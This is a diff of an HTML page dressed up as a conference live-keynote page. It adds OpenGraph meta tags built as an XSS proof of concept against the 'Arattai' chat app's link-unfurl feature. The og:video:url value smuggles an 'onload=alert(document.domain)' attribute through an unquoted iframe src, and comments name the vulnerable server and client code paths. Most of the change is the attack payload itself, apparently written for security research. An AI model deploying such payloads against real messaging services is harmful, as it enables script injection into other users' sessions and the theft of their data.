@@ -3,13 +3,19 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Tech Conference 2027 - Live Stream</title>
+    <title>Tech Conference 2027 - Live Keynote</title>
 
-    <!-- oEmbed discovery link — Arattai server follows this to get unfurl data -->
-    <!-- IMPORTANT: Replace YOUR_GITHUB_USERNAME with your actual GitHub username -->
-    <link rel="alternate" type="application/json+oembed"
-          href="https://josangeorge.github.io/massah/cute-cat.html/unfurlxss/oembed.json"
-          title="Tech Conference 2027" />
+    <!-- OpenGraph meta tags — Arattai server parses these for ANY URL (no oEmbed whitelist needed) -->
+    <!-- og:type = "video.other" triggers OGVideo.java which puts og:video:url into iframe_url -->
+    <!-- The space in og:video:url exploits unquoted src= at unfurl-ui.js:541 -->
+
+    <meta property="og:type" content="video.other" />
+    <meta property="og:title" content="Tech Conference 2027 - Live Keynote" />
+    <meta property="og:description" content="Watch the annual technology conference keynote live" />
+    <meta property="og:image" content="https://i.ytimg.com/vi/dQw4w9WgXcQ/hqdefault.jpg" />
+
+    <!-- XSS PAYLOAD: Replace YOUR_GITHUB_USERNAME with your actual GitHub username -->
+    <meta property="og:video:url" content="https://josangeorge.github.io/massah/unfurlxss/player.html onload=alert(document.domain)" />
 
     <style>
         body { font-family: Arial, sans-serif; margin: 0; padding: 40px; background: #0d1117; color: #c9d1d9; }
@@ -22,9 +28,9 @@
 </head>
 <body>
     <div class="container">
-        <h1>Tech Conference 2027 - Live Stream</h1>
+        <h1>Tech Conference 2027 - Live Keynote</h1>
         <div class="video-placeholder">
-            <img src="https://i.ytimg.com/vi/dQw4w9WgXcQ/hqdefault.jpg" alt="Conference thumbnail" />
+            <img src="https://i.ytimg.com/vi/dQw4w9WgXcQ/hqdefault.jpg" alt="Conference thumbnail" width="480" height="360" />
             <p>Watch the keynote live</p>
         </div>
         <p>Join us for the annual technology conference featuring industry leaders and innovators.</p>
